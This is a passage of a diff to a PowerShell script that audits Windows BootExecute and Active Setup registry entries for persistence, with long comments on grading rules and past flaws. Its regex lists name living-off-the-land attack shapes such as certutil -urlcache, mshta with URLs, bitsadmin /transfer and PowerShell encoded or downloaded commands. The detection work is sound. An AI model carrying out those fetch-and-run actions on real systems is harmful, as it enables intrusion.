@@ -10,15 +10,26 @@
 # row: Section 5 read CLEAN whatever they held. THREAT_MODEL claimed Active
 # Setup coverage that did not exist.
 #
-# THE SHAPE OF THE RULES: DEFAULT-DENY. This is the third version. The first
-# read "[OK] ... (signed by Microsoft Windows)" for 11 of 17 hostile lines.
-# The second judged what a program is handed, but still fell through to [OK]
-# for whatever it did not recognise, and an independent review of its final
-# tree found eleven more ways in (a staging folder spelled C:\Users\.\Public,
-# ssh.exe under Program Files, a renamed cmd.exe, `updater /s` read as
-# Windows' own argument-only entry, autofmt told to format a volume at boot).
-# So [OK] is now reachable only when the check can account for the WHOLE
-# line; everything it cannot account for is named.
+# THIS IS THE FOURTH VERSION, and each of the first three read [OK] or [INFO]
+# for attack lines with every test green:
+#   1  "[OK] ... (signed by Microsoft Windows)" for 11 of 17 hostile lines:
+#      a signature on a host was read as evidence about what it is handed.
+#   2  judged what a program is handed, but let through whatever it did not
+#      recognise (a staging folder spelled C:\Users\.\Public, ssh.exe under
+#      Program Files, a renamed cmd.exe, autofmt told to format a volume).
+#   3  default-deny, and still wrong three ways, found by two reviews of its
+#      final tree: (a) it compared text the way a dictionary does, so a soft
+#      hyphen in a path, U+212A for k and a Turkish regional format all
+#      changed what a rule matched; (b) [OK] was given by folder and file
+#      name, to any Microsoft- or Google-signed file put there; (c) another
+#      vendor's signed program was [INFO] unless its arguments LOOKED like
+#      code or an address -- default-allow again, one tier down. Its line
+#      for a Microsoft boot program also told the reader to restart, which
+#      is when the entry runs.
+# The rules below are what those three taught.
+#
+# EXACT COMPARISONS. Every comparison of text that came from the registry is
+# by character code; see the comment above Get-AsciiFold.
 #
 # BOOTEXECUTE (T1547.001). MITRE lists the BootExecute value of
 # HKLM\SYSTEM\CurrentControlSet\Control\Session Manager under Registry Run
@@ -33,21 +44,30 @@
 # executables listed". chkntfs (learn.microsoft.com/windows-server/
 # administration/windows-commands/chkntfs) rewrites the autochk entry's
 # arguments -- /x excludes volumes (autochk /k:C *), /c schedules one -- so
-# switches and \??\<volume> arguments on autochk are Windows' own. The
-# siblings BootExecuteNoPnpSync, SetupExecute and PlatformExecute are run by
-# the same Session Manager and are empty or absent on a normal machine.
+# switches and \??\<volume> arguments on autochk are Windows' own. The other
+# values read here (BootExecuteNoPnpSync, SetupExecute, SetupExecuteNoPnpSync,
+# PlatformExecute, Execute, S0InitialCommand) are run by the same Session
+# Manager and are empty or absent on a normal machine.
 #   OK       autochk with only switches, `*` and \??\<volume> arguments,
-#            separated by spaces or tabs. Nothing else.
-#   WARNING  any other entry whose image is validly signed. That includes
-#            Microsoft's own natives: a native tool does what it is told
-#            (autofmt formats a volume), and Windows servicing can leave
-#            poqexec in SetupExecute while an update waits for a restart --
-#            the line says to restart and run the audit again. An antivirus
-#            boot-time scanner is named with its signer. Also: an image that
-#            is not on disk, could not be read, or is not a plain file on a
-#            local fixed drive (never opened); a value that is not text.
-#   CRITICAL an image in a staging path, or one that is not validly signed:
-#            an unsigned program running before Windows starts, as SYSTEM.
+#            separated by spaces or tabs -- and System32\autochk.exe itself
+#            validly signed by Microsoft, and not another of its tools under
+#            that name (its built-in name is autochk.exe, or it has none).
+#            Nothing else.
+#   WARNING  any other entry whose image is validly signed, Microsoft's own
+#            natives included: a native tool does what it is told (autofmt
+#            formats a volume). The line says the entry runs at the NEXT
+#            START of Windows and not to restart before reading it. Only the
+#            exact form Windows servicing leaves in SetupExecute while an
+#            update waits (poqexec.exe /display_progress
+#            \SystemRoot\WinSxS\pending.xml -- RECALLED, not measured) says
+#            that a pending restart removes it. An antivirus boot-time
+#            scanner is named with its signer. Also: an image that is not on
+#            disk, could not be read or verified, or is not a plain file on
+#            a local fixed drive (never opened); a value that is not text; an
+#            entry that names no program.
+#   CRITICAL an image in a staging path, or one that is not validly signed --
+#            autochk.exe included: an unsigned program running before Windows
+#            starts, as SYSTEM.
 #
 # ACTIVE SETUP (T1547.014). MITRE: "Adversaries may achieve persistence by
 # adding a Registry key to the Active Setup of the local machine ... under
@@ -55,101 +75,168 @@
 # StubPath", run at each user's next sign-in with that user's rights
 # (attack.mitre.org/techniques/T1547/014). Windows, Edge and Chrome all keep
 # StubPaths here, so presence is never the finding.
-#   The program is found the way CreateProcess finds it (Microsoft documents
-#   the order for a command line without a module name): each whitespace-
-#   separated prefix in turn, .exe added when the name has no extension, and
-#   the first try that EXISTS is the program, whatever its extension. Every
-#   prefix is tried, a forward slash is a separator, and paths are judged
-#   after Windows' own normalisation ('.', '..', doubled slashes, a trailing
-#   period: Microsoft, "File path formats on Windows systems") and, where the
-#   file exists, under its long name.
-#   CRITICAL attack-shaped content (the list persistence_eval uses, plus the
-#            Windows launchers url.dll FileProtocolHandler/OpenURL, shell32
-#            ShellExec_RunDLL and msiexec from a URL), or a staging folder in
-#            the line, in the program's real path, or in a file it is handed.
-#   [OK]     ONLY a line Windows, Edge or Chrome is known to keep (the table
-#            under this comment): a known program at its own location -- in
-#            System32 or SysWOW64 under the name Microsoft built it with, or
-#            Edge's Installer\setup.exe, Chrome's Installer\chrmstp.exe,
-#            Windows Mail's WinMail.exe -- validly signed, with the arguments
-#            it is known to carry, and for rundll32 and regsvr32 the known
-#            DLL, validly signed, in System32 or SysWOW64.
+#   DEFAULT-DENY, IN THREE TIERS.
+#   [OK]     ONLY a line Windows, Edge or Chrome is known to keep (the tables
+#            under this comment), and only when the file is the program its
+#            place and name say:
+#              - written with its full path and found at the first reading
+#                of the line (quoted, or its first word): one file, no other
+#                the line could mean;
+#              - at its own location: directly in System32 or SysWOW64, or
+#                Edge's ...\Application\<version>\Installer\setup.exe,
+#                Chrome's ...\Installer\chrmstp.exe, Windows Mail's
+#                WinMail.exe, under Program Files on the system drive;
+#              - signed by its maker, by the signer's WHOLE name ('Microsoft
+#                Windows', 'Microsoft Corporation', 'Microsoft Windows
+#                Publisher'; Chrome: 'Google LLC') -- a name that only begins
+#                with Microsoft signs other vendors' drivers;
+#              - built under the name it carries (the OriginalFilename of its
+#                version resource equals its file name; Chrome's installer
+#                carries none, which is accepted for it alone);
+#              - with arguments that are all in its list, and for rundll32
+#                and regsvr32 the known DLL: Microsoft's own file of that
+#                name, in System32 or SysWOW64, with the known entry point
+#                compared letter for letter.
 #            `cmd.exe /D /C start <full path>.exe ...` naming a file that
-#            exists is graded as that program.
+#            exists is graded as that program, by all of the above -- that
+#            exact shape only (without /D, cmd first runs whatever its
+#            AutoRun value holds).
 #            MEASURED on the CI runner (Windows Server, 2026-11-28): unregmp2
 #            /FirstLogon, ie4uinit -UserConfig, Rundll32 mscories.dll,Install
 #            (System32 and SysWOW64), iesetup.dll,IEHardenAdmin/IEHardenUser,
-#            Edge setup.exe and Chrome chrmstp.exe --configure-user-settings.
+#            Edge setup.exe and Chrome chrmstp.exe --configure-user-settings,
+#            and every signer and built-in name the rules lean on.
 #            RECALLED from Windows 10 and 11 desktops, not yet measured:
 #            WinMail.exe OCInstallUserConfigOE, regsvr32 themeui.dll and
 #            shell32.dll, `cmd.exe /D /C start ie4uinit.exe -ClearIconCache`,
 #            and `iedkcs32.dll,BrandIEActiveSetup SIGNUP` -- the one line
-#            allowed text after its entry point, by its exact text.
-#   INFO     listed, not cleared and not raised:
-#            a validly signed line that is not in the table -- a known setup
-#            program with other plain switches; rundll32 or regsvr32 with
-#            another validly signed DLL and nothing after the entry point;
-#            msiexec with a validly signed package, or with a product code
-#            (the package is not traced); another vendor's validly signed
-#            program that is handed nothing this check can recognise as code,
-#            an address or a host -- each only from an administrator-only
-#            folder;
-#            an entry switched off (a DWORD IsInstalled of 0); a missing
-#            program when every place Windows would try is absent and under
-#            an administrator-only folder (a stale entry); Windows' own two
-#            argument-only entries, by their EXACT text -- Themes Setup
-#            '/UserInstall' and Windows Desktop Update 'U', measured on the
-#            runner -- when nothing by that name is where Windows would look.
-#   WARNING  everything else, named: a program that is not validly signed; a
-#            script host, an interpreter or a script file; a Microsoft
-#            program that is not in the table, or is one of them in another
-#            folder or under another name; a known setup program with an
-#            argument this check cannot account for (anything after a
-#            rundll32 entry point, a URL, a path); another vendor's program
-#            handed unsigned code, a network path, an address or a host; a
-#            validly signed program or file in a folder a standard user may
-#            be able to write to (it can be replaced, or made to load a file
-#            placed beside it); a program that is missing where a file placed
-#            later would run, or named without its folder and found nowhere,
-#            or by a relative path, or inside each user's own profile; a path
-#            that is not a plain file on a local fixed drive; a StubPath that
-#            is not text, or is longer than any real one.
-#   NEVER OPENED: a path that is not a plain file on a local fixed drive -- a
-#   network path, a mapped or removable drive, a device name, a stream, a
-#   path that runs through a link or a cloud placeholder. Opening one would
-#   make the audit connect to a server the entry's author chose and offer it
-#   the auditor's credentials, and would break -readonly's "no network
-#   connections". Get-FileFacts is the one door to the disk for a path from
-#   the registry; the search-path lookup goes through it too, and -SelfTest
-#   reads this file's own syntax tree to prove nothing else touches a file.
-#   NOT COVERED, and said in the lines that depend on it: another account's
-#   own PATH folders (a bare name is looked up on THIS account's search
-#   path), the folder Windows starts the command in, folder permissions (the
-#   administrator-only test is by name; the ACL is not read), what a signed
-#   DLL's entry point or a signed program does with plain switches, what
-#   another vendor's program does with its own data files, the package an
-#   msiexec product code names, and whether Edge's, Chrome's or Windows
-#   Mail's file is the program its name says (the name Microsoft built a file
-#   with is compared only in System32 and SysWOW64).
+#            allowed text after its entry point, by its exact text. A
+#            recalled line that is wrong reads [INFO] or WARNING, never [OK]
+#            for something else.
+#   [INFO]   listed, NOT cleared and not raised. The closing line counts
+#            these apart from the known ones.
+#            - A validly signed line that is not in the tables: a known setup
+#              program with other plain switches; rundll32 or regsvr32 with
+#              another validly signed DLL from an administrator-only folder
+#              and nothing after the entry point; msiexec with a validly
+#              signed package and only its own switches, or with a product
+#              code (the package that code names is not traced).
+#            - Another vendor's validly signed program in an administrator-
+#              only folder whose every argument is a plain switch, a switch
+#              with a plain value, or a plain word directly after a bare
+#              switch (read as its value). The check judged its signature and
+#              its arguments, not what the program does: a signed
+#              remote-access tool with plain switches is listed here
+#              (tools\rmm_check.ps1 is what raises those).
+#            - A missing program when every place Windows would try is absent
+#              and, by its name, under an administrator-only folder (a stale
+#              entry).
+#            - Windows' own two argument-only entries, by their EXACT text
+#              ('/UserInstall' and 'U', measured on the runner), when nothing
+#              by that name is where Windows would look from this account.
+#            - An entry switched off (a DWORD IsInstalled of 0) whose command
+#              would not be raised.
+#   WARNING  everything else, named. A program that is not validly signed; a
+#            script host, an interpreter (by its file name or the name it
+#            was built with) or a script file; a Microsoft program that is
+#            not in the tables, or is one of them in another folder or under
+#            another name; a known setup program with an argument this check
+#            cannot account for (anything after a rundll32 entry point, a
+#            path, a URL, a property handed to msiexec); another vendor's
+#            program handed ANYTHING else (a path, a number, an address, a
+#            quoted string, a word on its own -- where a tool takes what to
+#            do or where to connect; the check cannot know what the program
+#            does with it); a validly signed program
+#            or file in a folder a standard user may be able to write to; a
+#            program that is missing where a file placed later would run, or
+#            named without its folder and found nowhere, or found twice, or
+#            by a relative path, or inside each user's own profile; an
+#            address where a program belongs; a path that is not a plain
+#            file on a local fixed drive; a StubPath that is not text, holds
+#            a control character, or is longer than any real one; a
+#            switched-off entry whose command would be raised.
+#   CRITICAL attack-shaped content that names the tool it abuses (mshta,
+#            certutil, bitsadmin, regsvr32 scrobj, rundll32 javascript,
+#            url.dll FileProtocolHandler/OpenURL, shell32 ShellExec_RunDLL,
+#            msiexec from a URL, MpCmdRun -DownloadFile), PowerShell's own
+#            shapes on a line that names powershell or pwsh, or a staging
+#            folder in the line, in the program's real path, or in a file it
+#            is handed.
+#   HOW A LINE IS READ. The program is found the way CreateProcess finds it
+#   (Microsoft documents the order for a command line without a module
+#   name): each prefix that ends at a space or a tab, in turn, .exe added
+#   when the name has no extension, the first that EXISTS. A forward slash
+#   is a separator. Paths are judged after Windows' own normalisation ('.',
+#   '..', doubled slashes, a trailing period: Microsoft, "File path formats
+#   on Windows systems") and, where the file exists, under the name the disk
+#   itself gives (GetLongPathName), so a short (8.3) name cannot hide a
+#   folder. Text from the registry is printed on one line, and a character
+#   outside plain ASCII by its number (<U+00AD>): the report goes through the
+#   console's code page, which draws a look-alike letter as the plain one.
+#   HOW WINDOWS STARTS A STUBPATH IS NOT MEASURED: should it go
+#   through the shell, a .com or .bat beside the .exe, or an App Paths entry,
+#   could answer to the same line. That is why [OK] needs the full path at
+#   the first reading, and why a file by the name as written (no .exe added)
+#   stops the check from saying "nothing runs".
+#   NEVER OPENED: a path that is not a plain file on a drive Windows reports
+#   as local and fixed -- a network path, a mapped or removable drive, a
+#   device name, a stream, a path that runs through a link or a cloud
+#   placeholder. Opening one would make the audit connect to a server the
+#   entry's author chose and offer it the auditor's credentials, and would
+#   break -readonly's "no network connections". (An external USB disk, a
+#   mounted disk image and a SUBST drive can report as fixed.) Every function
+#   that judges text from the registry is PURE: it reaches the disk only
+#   through $Probe (called from Get-FileFacts alone, after Test-OpenablePath)
+#   and $Which (from Find-OnSearchPath alone). -SelfTest reads this file's
+#   syntax tree and fails on any command, type, method or comparison operator
+#   in those functions that is not on a short list.
+#   NOT COVERED, and said in the lines that depend on it:
+#   - another account's own PATH folders (a name without a folder is looked
+#     up on THIS account's search path), and the folder Windows starts the
+#     command in;
+#   - folder permissions: "administrator-only" is by name, the ACL is not
+#     read;
+#   - what a signed program does with plain switches, what a signed DLL's
+#     entry point does, the package an msiexec product code names, and the
+#     files a known line reads on its own (ie4uinit -BaseSettings and
+#     BrandIEActiveSetup read .ins/.inf files this check does not);
+#   - a file placed beside a known program for it to load, and a folder
+#     turned into a link between this check's look at it and its read;
+#   - the certificate store: "validly signed" is Windows' answer, and a root
+#     certificate an attacker installed makes their file read as signed by
+#     any name. Checking a signature can also make Windows fetch a
+#     revocation list;
+#   - %SystemRoot%, %ProgramFiles% and the like are filled in from this
+#     process's environment.
 #   The native Installed Components key is read through the 64-bit registry
-#   view, and System32 through Sysnative, so a 32-bit PowerShell reads the
-#   real ones.
+#   view and System32 through Sysnative, and %ProgramFiles% is taken from
+#   %ProgramW6432%, so a 32-bit PowerShell judges the real ones.
 #
 # GAPS. Absence is decided only by ItemNotFoundException (the key) or by the
 # value list (the value). A key or value that could not be read is
 # `[WARNING] ... NOT performed`, with its own marker, never an all-clear.
 # Session Manager and the native Installed Components key exist on every
 # Windows, so their absence is a gap too; the Wow6432Node twin is optional.
+# A PATH folder that could not be searched (reached through a link, not on a
+# local fixed drive, not readable) and the lookup budget running out are gaps
+# as well. A PATH entry that is not a full path is said, not searched.
+# DEFERRALS. A PATH folder that a STANDARD-USER token is refused ("access
+# denied": another account's profile on a shared PATH) is explained by the
+# token, so on that token it is `[DEFERRED - ADMIN REQUIRED]`, counted
+# through dz_activesetup_deferred.txt, and never a row. The same refusal on
+# an administrator's token is a gap.
 #
 # MARKERS (in -MarkerDir): dz_bootexec.txt / dz_activesetup.txt hold the
 # finding severity; dz_bootexec_gap.txt / dz_activesetup_gap.txt the gap;
-# dz_bootas_done.txt is written last (the bats raise "produced no verdict"
-# without it).
+# dz_activesetup_deferred.txt a count of deferrals; dz_bootas_done.txt is
+# written last, and only when every other marker was (the bats raise
+# "produced no verdict" without it).
 #
 # Windows PowerShell 5.1 compatible. Read-only: registry and file reads,
 # Authenticode checks, marker writes. -SelfTest runs the pure graders only,
 # against a pretend disk whose answer for any file it was not given is
-# "absent" -- a test double that says "signed" by default tests nothing.
+# "absent" -- a test double that says "signed" by default tests nothing --
+# and runs its tables a second time under a Turkish regional format.
 
 [CmdletBinding()]
 param(
@@ -159,94 +246,143 @@ param(
     # case-insensitively, with a variable of the script.
     [string]$CiSessionKey = '',
     [string[]]$CiActiveSetupRoots = @(),
+    # Whether this process runs elevated: 1 yes, 0 no, -1 read it from the
+    # token (the live half does). A folder a standard-user token is refused is
+    # a deferral on that token and a gap on an administrator's.
+    [int]$Elevated = -1,
     [switch]$SelfTest
 )
 
 $ErrorActionPreference = 'Continue'
 
-# Strong command-content indicators, kept in sync with persistence_eval.ps1
-# and startup_eval.ps1.
-$script:StrongContent = @(
+# EXACT COMPARISONS ONLY. PowerShell's -eq, -contains and -match, and .NET's
+# one-argument StartsWith / EndsWith / IndexOf, compare the way a dictionary
+# does. They ignore characters that have no weight (a soft hyphen, a
+# zero-width space), and they fold case by language rules: U+212A KELVIN SIGN
+# equals k, U+0130 equals i, and under a Turkish regional format I no longer
+# equals i. The text judged here is chosen by whoever wrote the registry
+# entry, and the third version of this check read [OK] for
+# "C:\Windows\<soft hyphen>\System32\ie4uinit.exe" and for "autoch<KELVIN> *".
+# So: every comparison of such text is by character code. Case is folded for
+# A-Z only (Get-AsciiFold), patterns are written in lower case and matched
+# with -cmatch, and -SelfTest reads this file's syntax tree and fails on any
+# other comparison operator or string method in the functions below.
+$script:FoldEval = [System.Text.RegularExpressions.MatchEvaluator]{ param($m) $m.Value.ToLowerInvariant() }
+function Get-AsciiFold { param([string]$Text) return [regex]::Replace([string]$Text, '[A-Z]+', $script:FoldEval) }
+function Test-Same { param([string]$A, [string]$B) return [string]::Equals([string]$A, [string]$B, [StringComparison]::Ordinal) }
+function Test-InList {
+    param([string]$Item, [string[]]$List)
+    foreach ($x in $List) { if ([string]::Equals([string]$Item, [string]$x, [StringComparison]::Ordinal)) { return $true } }
+    return $false
+}
+function Test-Starts { param([string]$Text, [string]$Prefix) return ([string]$Text).StartsWith([string]$Prefix, [StringComparison]::Ordinal) }
+function Test-Ends { param([string]$Text, [string]$Suffix) return ([string]$Text).EndsWith([string]$Suffix, [StringComparison]::Ordinal) }
+function Get-IndexOf { param([string]$Text, [string]$Needle, [int]$Start = 0) return ([string]$Text).IndexOf([string]$Needle, $Start, [StringComparison]::Ordinal) }
+function Get-LastIndexOf { param([string]$Text, [string]$Needle) return ([string]$Text).LastIndexOf([string]$Needle, [StringComparison]::Ordinal) }
+# A name read from the DISK, compared with a name this check is looking for.
+# Windows ignores case for every letter there, not only A-Z, so these two
+# ignore case for every letter as well -- by character code, never by
+# language rules, and never skipping a character. They are used only where
+# the cautious answer is "the name is there".
+function Test-SameName { param([string]$A, [string]$B) return [string]::Equals([string]$A, [string]$B, [StringComparison]::OrdinalIgnoreCase) }
+function Test-StartsName { param([string]$Text, [string]$Prefix) return ([string]$Text).StartsWith([string]$Prefix, [StringComparison]::OrdinalIgnoreCase) }
+
+# Content that is an attack whatever program carries it, because it NAMES the
+# tool it abuses. Lower case: matched against Get-AsciiFold of the line.
+$script:ToolContent = @(
+    'mshta\s+https?:', 'mshta\s+javascript', 'mshtml(\.dll)?"?,\s*runhtmlapplication',
+    'certutil[^\r\n]*-urlcache', 'certutil[^\r\n]*-decode', 'bitsadmin[^\r\n]*/transfer',
+    'regsvr32[^\r\n]*/i:http', 'regsvr32[^\r\n]*scrobj', 'rundll32[^\r\n]*javascript',
+    'mpcmdrun[^\r\n]*-downloadfile', 'msiexec[^\r\n]*https?:',
+    # A signed Windows DLL host told to launch something else: these entry
+    # points run whatever they are handed.
+    'rundll32[^\r\n]*fileprotocolhandler', 'rundll32[^\r\n]*shellexec_rundll', 'rundll32[^\r\n]*\bopenurl\b'
+)
+# PowerShell's own attack shapes (the list persistence_eval.ps1 and
+# startup_eval.ps1 use). Applied only to a line that names powershell or
+# pwsh: "--enc utf8" on another vendor's program is not an encoded command.
+$script:PowerShellContent = @(
     '-enc(odedcommand)?\b',
-    '-e\s+[A-Za-z0-9+/=]{24,}',
+    '-e\s+[a-z0-9+/=]{24,}',
     'frombase64string',
     'downloadstring', 'downloadfile',
     '(invoke-webrequest|\biwr\b|\bcurl\b|\bwget\b)[^\r\n]*https?:',
-    '(iex|invoke-expression)\s*[\(\$]', '\|\s*(iex|invoke-expression)\b',
-    'mshta\s+https?:', 'mshta\s+javascript', 'mshtml,runhtmlapplication',
-    'certutil[^\r\n]*-urlcache', 'certutil[^\r\n]*-decode', 'bitsadmin[^\r\n]*/transfer',
-    'regsvr32[^\r\n]*/i:http', 'regsvr32[^\r\n]*scrobj', 'rundll32[^\r\n]*javascript'
+    '(iex|invoke-expression)\s*[\(\$]', '\|\s*(iex|invoke-expression)\b'
 )
-# A signed Windows DLL host told to launch something else: these exports run
-# whatever they are handed, and msiexec installs from a URL.
-$script:LauncherContent = @('fileprotocolhandler', 'shellexec_rundll', '\bopenurl\b', 'msiexec[^\r\n]*https?:')
 # Staging paths, anchored (\Users\Public\, never a bare \Public\: CLAUDE.md).
-$script:StagingRx = '\\Temp\\|\\Downloads\\|\\Users\\Public\\|\\\$Recycle|\\ProgramData\\update'
+$script:StagingRx = '\\temp\\|\\downloads\\|\\users\\public\\|\\\$recycle|\\programdata\\update'
 $script:ScriptHostNames = @('powershell.exe', 'pwsh.exe', 'cmd.exe', 'wscript.exe', 'cscript.exe', 'mshta.exe')
-# Another vendor's interpreters: what they run is in a file this check does
-# not read. A list, so incomplete by nature; an unknown one is still judged
-# on what it is handed.
-$script:InterpreterRx = '^(?i)(python(w)?[\d.]*|py(w)?|node|java(w)?|perl|ruby(w)?|php(-cgi|-win)?|autohotkey\w*|lua[\d.]*|tclsh[\d.]*|wish[\d.]*|deno|bun|bash|sh)\.exe$'
-$script:ScriptExt = @('.vbs', '.vbe', '.js', '.jse', '.wsf', '.wsh', '.hta', '.ps1', '.bat', '.cmd')
-# The name of a host inside another program's arguments (--launcher="cmd /c
-# ..."): the work is handed on. Not a switch that merely is called /cmd.
-$script:HostNameRx = '(?i)(?<![\w.\\/-])(powershell|pwsh|cmd|wscript|cscript|mshta|rundll32|regsvr32|msiexec)(\.exe)?(?![\w.-])'
+# Programs that run what they are told, under whatever file name.
 $script:HostLeaves = @('powershell.exe', 'pwsh.exe', 'cmd.exe', 'wscript.exe', 'cscript.exe', 'mshta.exe', 'rundll32.exe', 'regsvr32.exe', 'msiexec.exe')
-# File types that are code to whatever is handed them.
-$script:CodeExtRx = '(?i)\.(exe|dll|ocx|cpl|scr|com|pif|bat|cmd|ps1|psm1|psd1|vbs|vbe|js|jse|wsf|wsh|wsc|hta|msi|msp|mst|jar|class|py|pyw|rb|pl|php|ahk|lua|tcl|sh|lnk|inf|sct|xsl|reg|msc|application|gadget)$'
-# An address in an argument: scheme://, or a script scheme.
-$script:UrlRx = '(?i)\b[a-z][a-z0-9+.-]{1,15}://[^ \t]*|\b(?:javascript|vbscript):'
-# A network endpoint in an argument: an IPv4 address, user@host, host:port
-# (a host has a letter in it, so 12:30 is a time). A tunnel or a remote
-# shell needs no file, only somewhere to connect.
-$script:EndpointRx = '(?<![\w.])(?:\d{1,3}\.){3}\d{1,3}(?![\w.])|[\w.-]+@[\w-]+(?:\.[\w-]+)*|(?<![\w\\/.-])(?=[A-Za-z0-9.-]*[A-Za-z])[A-Za-z0-9][A-Za-z0-9-]*(?:\.[A-Za-z0-9][A-Za-z0-9-]*)*:\d{2,5}(?!\d)'
+# Another vendor's interpreters, by the file's name or by the name it was
+# built with: what they run is in a file this check does not read. A list,
+# so incomplete by nature; any other vendor program is still held to
+# "nothing but plain switches".
+$script:InterpreterRx = '^(python(w)?[0-9.]*|py(w)?|node|java(w)?|perl|ruby(w)?|php(-cgi|-win)?|autohotkey[a-z0-9_]*|autoit3?(_x64)?|lua[0-9.]*|tclsh[0-9.]*|wish[0-9.]*|deno|bun|bash|sh)\.exe\z'
+$script:ScriptExt = @('.vbs', '.vbe', '.js', '.jse', '.wsf', '.wsh', '.hta', '.ps1', '.bat', '.cmd')
+# Signer names that are Microsoft itself. "Microsoft Windows Hardware
+# Compatibility Publisher" and other names that only begin with Microsoft
+# sign OTHER vendors' code, so the test is the whole name. MEASURED on the CI
+# runner 2026-11-28: every System32 file reads 'Microsoft Windows', Edge's
+# installer 'Microsoft Corporation'.
+$script:MicrosoftSigners = @('Microsoft Windows', 'Microsoft Corporation', 'Microsoft Windows Publisher')
 # Folders under the Windows folder that standard users can write to on a
 # default install (the published AppLocker-bypass folder lists). Used only to
 # make a verdict MORE cautious: a missing file there is not "stale".
-$script:UserWritableWindowsRx = '(?i)\\(Tasks|tracing|Registration\\CRMLog|debug\\WIA|FxsTmp|com\\dmp|spool\\PRINTERS|spool\\SERVERS|spool\\drivers\\color|Tasks_Migrated|Crypto\\RSA\\MachineKeys)\\'
+$script:UserWritableWindowsRx = '\\(tasks|tracing|registration\\crmlog|debug\\wia|fxstmp|com\\dmp|spool\\printers|spool\\servers|spool\\drivers\\color|tasks_migrated|crypto\\rsa\\machinekeys)\\'
 # A device name is not a file: opening CON waits for a keyboard. With or
 # without an extension, trailing spaces or periods, and the superscript
 # digits Windows also accepts after COM and LPT.
-$script:DeviceNameRx = '^(?i)(CON|PRN|AUX|NUL|COM[0-9\u00B9\u00B2\u00B3]|LPT[0-9\u00B9\u00B2\u00B3]|CONIN\$|CONOUT\$|CLOCK\$)[ ]*(\.[^\\]*)?[ .]*$'
+$script:DeviceNameRx = '^(con|prn|aux|nul|com[0-9\u00B9\u00B2\u00B3]|lpt[0-9\u00B9\u00B2\u00B3]|conin\$|conout\$|clock\$)[ ]*(\.[^\\]*)?[ .]*\z'
 # Windows' own argument-only StubPaths, by exact text (measured on the CI
 # runner, 2026-11-26): Themes Setup {2C7339CF-2B09-4501-B3F3-F3508C9228ED}
 # and Windows Desktop Update {89820200-ECBD-11cf-8B85-00AA005B4340}. Exact,
-# because "a bare word that resolves to nothing" is also what an entry
-# waiting for its file looks like.
+# character for character, because "a bare word that resolves to nothing" is
+# also what an entry waiting for its file looks like.
 $script:StockArgOnly = @('/UserInstall', 'U')
 # THE LINES WINDOWS, EDGE AND CHROME ARE KNOWN TO KEEP HERE. [OK] means one
-# of these and nothing else: a known program at its own location, with
-# arguments it is known to carry. Any other validly signed line is [INFO]:
-# listed, not cleared. MEASURED on the CI runner (Windows Server, 2026-11-28)
-# unless marked recalled; a recalled line that is wrong reads as [INFO] or as
-# a WARNING, never as [OK] for something else.
-$script:KnownArgs = @{
-    # -UserConfig measured; the other three recalled (Windows 7 to 11).
-    'ie4uinit.exe' = @('-UserConfig', '-ClearIconCache', '-BaseSettings', '-UserIconConfig')
-    'unregmp2.exe' = @('/FirstLogon', '/ShowWMP')
-    # Edge's Installer\setup.exe; --channel recalled from older versions.
-    'setup.exe'    = @('--configure-user-settings', '--verbose-logging', '--system-level', '--msedge', '--channel=stable', '--channel=beta', '--channel=dev')
-    'chrmstp.exe'  = @('--configure-user-settings', '--verbose-logging', '--system-level', '--channel=stable', '--channel=beta', '--channel=dev')
+# of these and nothing else. A known program must be written with its full
+# path, sit at its own location, be signed by its maker and carry the name it
+# was built with (its version resource); its arguments must all be in its
+# list below (lower case; compared after folding A-Z). Any other validly
+# signed line is [INFO]: listed, not cleared. MEASURED on the CI runner
+# (Windows Server, 2026-11-28) unless marked recalled; a recalled line that
+# is wrong then reads [INFO] or WARNING, never [OK] for something else.
+function Get-KnownArgs {
+    param([string]$Leaf)
+    # -userconfig measured; -cleariconcache recalled (Windows 10 and 11).
+    # Not here on purpose: -basesettings, which reads an .inf beside the
+    # program and runs what it lists (a known way to abuse a copy of it).
+    if (Test-Same $Leaf 'ie4uinit.exe') { return @('-userconfig', '-cleariconcache') }
+    if (Test-Same $Leaf 'unregmp2.exe') { return @('/firstlogon', '/showwmp') }
+    # Edge's Installer\setup.exe and Chrome's chrmstp.exe: all measured.
+    if (Test-Same $Leaf 'setup.exe') { return @('--configure-user-settings', '--verbose-logging', '--system-level', '--msedge') }
+    if (Test-Same $Leaf 'chrmstp.exe') { return @('--configure-user-settings', '--verbose-logging', '--system-level') }
     # Recalled.
-    'winmail.exe'  = @('OCInstallUserConfigOE')
+    if (Test-Same $Leaf 'winmail.exe') { return @('ocinstalluserconfigoe') }
+    return @()
 }
-# rundll32: "<dll>,<entry point>" with the DLL in System32 or SysWOW64. The
-# last is RECALLED ("Browser Customizations",
-# {60B49E34-C7CC-11D0-8953-00A0C90347FF}, Windows 7 to 10) and is the only
-# line allowed text after its entry point, by its exact text.
-$script:KnownDllCalls = @('iesetup.dll,IEHardenAdmin', 'iesetup.dll,IEHardenUser', 'mscories.dll,Install', 'iedkcs32.dll,BrandIEActiveSetup SIGNUP')
-# regsvr32: one DLL in System32 or SysWOW64 and exactly these switches (in
-# lower case, sorted by character code). Both RECALLED (older Windows; today's keep '/UserInstall' and
-# 'U' alone, which is measured).
-$script:KnownRegsvr = @('themeui.dll /i:/userinstall /n /s', 'shell32.dll /i:u /n /s')
-# A path written with one of these names a different file for every user;
-# this audit sees only its own account's copy.
-$script:PerUserVars = @{ USERPROFILE = 'USERPROFILE'; USERNAME = 'USERPROFILE'; APPDATA = 'APPDATA'; LOCALAPPDATA = 'LOCALAPPDATA'; HOMEPATH = 'HOMEPATH' }
-$script:BootValues = @('BootExecute', 'BootExecuteNoPnpSync', 'SetupExecute', 'PlatformExecute')
+# rundll32: "<dll leaf, lower case>|<entry point, exact>|<text after it,
+# exact>", the DLL being Microsoft's own file of that name in System32 or
+# SysWOW64. An entry point's name is matched by the loader letter for letter,
+# so it is compared that way. The last line is RECALLED ("Browser
+# Customizations", {60B49E34-C7CC-11D0-8953-00A0C90347FF}, Windows 7 to 10)
+# and is the only one allowed text after its entry point.
+$script:KnownDllCalls = @('iesetup.dll|IEHardenAdmin|', 'iesetup.dll|IEHardenUser|', 'mscories.dll|Install|', 'iedkcs32.dll|BrandIEActiveSetup|SIGNUP')
+# regsvr32: "<dll leaf>|<switches, lower case, sorted by character code>".
+# Both RECALLED (older Windows; today's keep '/UserInstall' and 'U' alone,
+# which is measured).
+$script:KnownRegsvr = @('themeui.dll|/i:/userinstall /n /s', 'shell32.dll|/i:u /n /s')
+# Session Manager values that hold programs it runs. BootExecute and
+# SetupExecute are Microsoft's documented pair; the others are read by the
+# same code (Sysinternals Autoruns lists Execute and S0InitialCommand under
